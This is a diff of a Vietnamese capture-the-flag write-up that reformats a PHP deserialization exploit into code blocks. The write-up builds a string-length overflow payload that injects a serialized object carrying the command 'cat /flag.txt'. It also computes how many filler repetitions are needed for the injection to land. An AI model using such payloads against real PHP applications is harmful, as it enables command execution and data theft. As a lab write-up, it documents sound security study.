@@ -53,13 +53,22 @@ echo serialize($x);
 ?>
 ```
 
-**Chuỗi serialize:** O:8:"SixSeven":1:{s:4:"data";a:2:{s:6:"params";s:9:"loveiswar";s:7:"command";s:13:"cat /flag.txt";}}
+**Chuỗi serialize:**
+```
+O:8:"SixSeven":1:{s:4:"data";a:2:{s:6:"params";s:9:"loveiswar";s:7:"command";s:13:"cat /flag.txt";}}
+```
 
-Ta cần tạo payload để nhập vào `name` với phần bị tràn là `";s:4:"wish";O:8:"SixSeven":1:{s:4:"data";a:2:{s:6:"params";s:9:"loveiswar";s:7:"command";s:13:"cat /flag.txt";}}} `
+Ta cần tạo payload để nhập vào `name` với phần bị tràn là:
+```
+";s:4:"wish";O:8:"SixSeven":1:{s:4:"data";a:2:{s:6:"params";s:9:"loveiswar";s:7:"command";s:13:"cat /flag.txt";}}}
+```
 
 Chuỗi này có độ dài là 115. Gọi x là số lần lặp lại chuỗi `devobass`. Để web có thể đọc hết phần bị tràn, ta có 8x + 115 ≤ 13x ⇔ x ≥ 23
 
-Vậy ta tạo payload: `[devobassx23]";s:4:"wish";O:8:"SixSeven":1:{s:4:"data";a:2:{s:6:"params";s:9:"loveiswar";s:7:"command";s:13:"cat /flag.txt";}}} `
+Vậy ta tạo payload:
+```
+[devobassx23]";s:4:"wish";O:8:"SixSeven":1:{s:4:"data";a:2:{s:6:"params";s:9:"loveiswar";s:7:"command";s:13:"cat /flag.txt";}}}
+```
 
 <img width="736" height="552" alt="image" src="https://github.com/user-attachments/assets/07612e43-c7b3-46ec-a00b-f4bb1aa796d3" />
 
